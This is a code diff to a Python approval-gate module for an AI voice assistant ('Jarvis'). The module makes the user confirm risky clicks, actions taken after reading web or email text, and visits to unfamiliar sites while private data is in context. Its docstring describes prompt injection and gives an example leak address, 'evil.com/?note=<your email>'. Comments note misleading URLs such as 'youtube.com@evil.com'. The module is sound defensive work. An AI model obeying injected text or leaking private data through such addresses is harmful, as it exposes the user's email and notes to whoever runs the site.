@@ -7,26 +7,37 @@ this file to...". The model can't reliably tell such text from your own words.
 So the decision is not left to the model. This file is plain code, which no
 text can talk round.
 
-Two things need your yes:
+Three things need your yes:
   1. A risky click (Send, Buy, Delete...), always. clicking.py asks for it
      through request().
-  2. Any action that could do damage, when Jarvis has read text from outside
-     (a web page, your email) earlier in the same request. Before that it has
-     only your words to go on, so "type hello" is never questioned.
+  2. Any action that could do damage, while text from outside (a web page, your
+     email) is in the conversation. Before that Jarvis has only your words to
+     go on, so "type hello" is never questioned. The text can still steer the
+     model in your NEXT request, so the care lasts as long as the text does:
+     until it is trimmed away or the conversation ends (see read_earlier).
+  3. Opening an address you did not give, while something private (your email,
+     your notes) is in the conversation. An address can carry text to whoever
+     runs that site: opening evil.com/?note=<your email> is enough to leak it.
+
+A command with one fixed meaning ("next tab", instant.py) is never questioned:
+plain code reads it from your own words, and the model has no part in it.
 
 How a yes works:
   - The question is written HERE, from the action itself. The model doesn't
     phrase it, so it can't ask you about one thing and do another.
   - The action is stored. If your next message is a clear yes, brain.py runs
     exactly that stored action; the model is not asked to repeat it.
-  - Any other answer drops it, and Jarvis stays careful for that request too,
-    because the outside text is still in the conversation.
+  - Any other answer drops it, and Jarvis stays careful, because the outside
+    text is still in the conversation.
   - A yes covers the rest of that request (so a form with five boxes is one
-    question, not five), except risky clicks, which are always asked about.
+    question, not five), except risky clicks, which are always asked about,
+    and addresses on a site you have not agreed to yet.
 
 What this does NOT cover: text on your screen (look_at_screen) doesn't count
-as outside text, or Jarvis would ask each time you say "fill this in". And
-read_webpage itself is not questioned, although a web address can carry data.
+as outside or private text, or Jarvis would ask each time you say "fill this
+in". A web search is not questioned: its words go to Google, not to a site
+somebody else runs. And once you have said yes to a browser script, a later
+script in the same request could hide an address by gluing it from pieces.
 """
 
 import contextlib
@@ -34,6 +45,7 @@ import json
 import re
 import threading
 from dataclasses import dataclass
+from urllib.parse import urlsplit
 
 from jarvis.tools.screen import front_window_title
 
@@ -48,6 +60,13 @@ OUTSIDE_TEXT = {
     "alfred_calendar": "your calendar",
     "alfred_mail": "your mail",
     "alfred_notes": "your notes",
+    "GMAIL_FETCH_EMAILS": "your email",  # these two come from tools/composio_tools.py
+    "GOOGLECALENDAR_EVENTS_LIST": "your calendar",
+}
+# Tools that bring in something private -> what to call it in the question.
+PRIVATE_TEXT = {name: what for name, what in OUTSIDE_TEXT.items() if name not in ("web_search", "read_webpage")} | {
+    "use_browser": "a page in your signed-in browser",
+    "read_notes": "your notes",
 }
 # Tools that can do damage with it.
 GUARDED = frozenset({"click", "type_text", "press_keys", "use_browser", "claude_code_start"})
@@ -65,6 +84,15 @@ _THANKS = re.compile(r"\bthank(?:s| you)\b", re.I)
 _WEAK_YES = re.compile(r"\b(?:ok|okay|sure)\b", re.I)
 _ANY_YES = re.compile(rf"\b(?:{_YES})\b", re.I)
 
+# What a tool's result says when the tool brought nothing in. Compared whole,
+# never by how they start: a web page chooses its own title, so one called
+# "Not done" must not pass for a page that was never read.
+STOPPED = "Not finished: the user pressed stop."
+WAITS = "Not done: an earlier step waits for the user's yes."
+NEVER_RAN = "Not done: an error ended the request first."
+ERASED = "It ran, but its text was not kept after the error. Read it again if needed."
+_NOTHING_READ = frozenset({STOPPED, WAITS, NEVER_RAN, ERASED})
+
 
 @dataclass(frozen=True)
 class Pending:
@@ -72,7 +100,7 @@ class Pending:
     question: str
     name: str  # the tool...
     arguments: str  # ...and its arguments, as the model sent them (JSON text)
-    source: str | None  # the outside text read before it, or None (a risky click on its own)
+    settles: bool  # does the yes also cover typing, clicking... for the rest of that request?
 
 
 # One open question per conversation: conversation id -> (the action, was it
@@ -106,11 +134,8 @@ def _drop_old_voice(session_id: str) -> None:
             del _waiting[other]
 
 
-def begin(session_id: str, text: str, voice: bool = False) -> tuple[Pending | None, str | None]:
-    """
-    A new request starts. Returns (the stored action you just approved or None,
-    the outside text to be careful about from the start or None).
-    """
+def begin(session_id: str, text: str, voice: bool = False) -> Pending | None:
+    """A new request starts. Returns the stored action it says yes to, or None."""
     global _requested
     _requested = None  # left over from a request that was stopped
     with _waiting_lock:
@@ -118,10 +143,7 @@ def begin(session_id: str, text: str, voice: bool = False) -> tuple[Pending | No
             _drop_old_voice(session_id)
         # A question can be answered once, by the very next message.
         entry = _waiting.pop(session_id, None)
-    if entry is None:
-        return None, None
-    pending = entry[0]
-    return (pending if is_yes(text) else None), pending.source
+    return entry[0] if entry is not None and is_yes(text) else None
 
 
 def wait_for(session_id: str, pending: Pending, voice: bool = False) -> None:
@@ -182,21 +204,111 @@ def covers(label: str) -> bool:
     return _approved is not None and label.casefold() in _approved.casefold()
 
 
-# --- asked by brain.py (acting after reading outside text) --------------------
-def question_for(name: str, arguments: str, source: str) -> str:
-    """The question for a guarded action, built from what it would really do."""
-    return f"I've just read {source}, so I'm checking first. Shall I {describe(name, arguments)}?"
+# --- asked by brain.py (acting after reading outside or private text) ---------
+def read_earlier(messages: list[dict], tools: dict[str, str]) -> str | None:
+    """
+    Is text from one of these tools (OUTSIDE_TEXT or PRIVATE_TEXT) in the
+    conversation? Returns what to call the newest one, or None.
+
+    Worked out from the messages themselves each time, not remembered in a
+    flag: so it is true exactly as long as the model can see the text, also
+    after old messages were trimmed away.
+    """
+    newest = None
+    names: dict[str, str] = {}  # call id -> tool, for the latest calls: a model may use the same ids again
+    for message in messages:
+        for call in message.get("tool_calls", ()):
+            names[call["id"]] = call["function"]["name"]
+        if message["role"] == "tool" and message["content"] not in _NOTHING_READ:
+            newest = tools.get(names[message["tool_call_id"]], newest)
+    return newest
+
+
+def must_ask(name: str, arguments: str, outside: str | None, private: str | None,
+             said: str, agreed: set[str], settled: bool) -> Pending | None:
+    """
+    Does this action need your yes first? Returns the question to store, or None.
+      outside, private  what was read before the model asked for this (read_earlier)
+      said              your own words in this conversation
+      agreed            the sites you said yes to in this request
+      settled           a yes already covers the rest of this request
+    """
+    if outside and name in GUARDED and not settled:
+        return Pending(_question(outside, name, arguments), name, arguments, settles=True)
+    if private and any(not _familiar(address, said, agreed) for address in addresses(name, arguments)):
+        # This yes is for this site only: it must not switch the care for typing
+        # and clicking off. Nor on again, if an earlier yes had settled it.
+        return Pending(_question(private, name, arguments), name, arguments, settles=settled)
+    return None
+
+
+def _question(source: str, name: str, arguments: str) -> str:
+    """Built from what the action would really do, never from the model's words."""
+    return f"I've read {source}, so I'm checking first. Shall I {describe(name, arguments)}?"
+
+
+def _arguments(arguments: str) -> dict:
+    try:
+        args = json.loads(arguments or "{}")
+    except json.JSONDecodeError:
+        return {}
+    return args if isinstance(args, dict) else {}
+
+
+def addresses(name: str, arguments: str) -> list[str]:
+    """The web addresses an action would open (for a browser script: the ones written in it)."""
+    args = _arguments(arguments)
+    if name == "use_browser":
+        return re.findall(r"""https?://[^\s'"`<>]+""", str(args.get("code", "")), re.I)
+    if name in ("open_website", "read_webpage"):
+        address = str(args.get("url", ""))
+        # Completed exactly as those two tools do it, so both read the same site.
+        return [address if address.startswith(("http://", "https://")) else "https://" + address]
+    return []
+
+
+def site_of(address: str) -> str | None:
+    """
+    The site an address really leads to ("www." left out), or None when it is
+    written so that a person or a program could read it wrongly: browsers take
+    "\\" for "/", and in "youtube.com@evil.com" the site is evil.com.
+    """
+    try:
+        parts = urlsplit(address)
+        site = parts.hostname
+    except ValueError:  # not an address at all
+        return None
+    if not site or re.search(r"[\\\s\x00-\x1f]", address) or re.search(r"[@%]", parts.netloc):
+        return None
+    return site.rstrip(".").removeprefix("www.")
+
+
+# Your own mail and calendar: "open my mail" is the usual next step after
+# hearing what is in it, and an address there can't hand anything to a stranger.
+# Not docs.google.com: anybody can put a form there that an address fills in and sends.
+_OWN_SITES = frozenset({"mail.google.com", "calendar.google.com"})
+
+
+def _familiar(address: str, said: str, agreed: set[str]) -> bool:
+    """Did you give this site yourself, or say yes to it?"""
+    site = site_of(address)
+    if site is None:
+        return False
+    if site in _OWN_SITES or site in agreed:
+        return True
+    # Said in full ("open cricbuzz.com"). The whole name must match: saying
+    # "youtube.com" does not cover "youtube.com.evil.net".
+    if re.search(rf"(?<![\w.-]){re.escape(site)}(?![\w-]|\.\w)", said, re.I):
+        return True
+    # Said by name ("open YouTube"). Only for name.com: other endings are easy
+    # to buy (youtube.xyz), and a subdomain can belong to anyone (evil.github.io).
+    name, _, ending = site.partition(".")
+    return ending == "com" and len(name) > 2 and re.search(rf"(?<![\w.-]){re.escape(name)}(?![\w.-]*\w)", said, re.I) is not None
 
 
 def describe(name: str, arguments: str) -> str:
     """What a guarded action would really do, in words ('click "Send"'), from its arguments."""
-    try:
-        args = json.loads(arguments or "{}")
-    except json.JSONDecodeError:
-        args = {}
-    if not isinstance(args, dict):
-        args = {}
-
+    args = _arguments(arguments)
     if name == "click":
         action = f'click "{_short(args.get("target"))}"'
     elif name == "type_text":
@@ -205,10 +317,17 @@ def describe(name: str, arguments: str) -> str:
         action = f'press {_short(args.get("keys"), 40)} in "{_short(front_window_title(), 40)}"'
     elif name == "claude_code_start":
         action = f'start a Claude Code job in {args.get("folder") or "Documents"}: "{_short(args.get("task"))}"'
+    elif name in ("open_website", "read_webpage"):
+        address = addresses(name, arguments)[0]
+        what = "open" if name == "open_website" else "read"
+        # The start is always the site itself, then what the address carries.
+        action = f"{what} {_short(address.split('://', 1)[1], 80)}"
+        if site_of(address) is None:
+            action += ", an address written in a misleading way"
     else:  # use_browser
         # The addresses written in the script. One can be hidden (glued
         # together from pieces), so an unnamed site is said to be unknown.
-        sites = sorted(set(re.findall(r"https?://(?:www\.)?([\w.-]+)", str(args.get("code", "")))))
+        sites = sorted({site_of(a) or f"a misleading address ({_short(a, 60)})" for a in addresses(name, arguments)})
         action = f"run a script in your signed-in browser on {', '.join(sites) or 'a site it does not name'}"
     return action
 
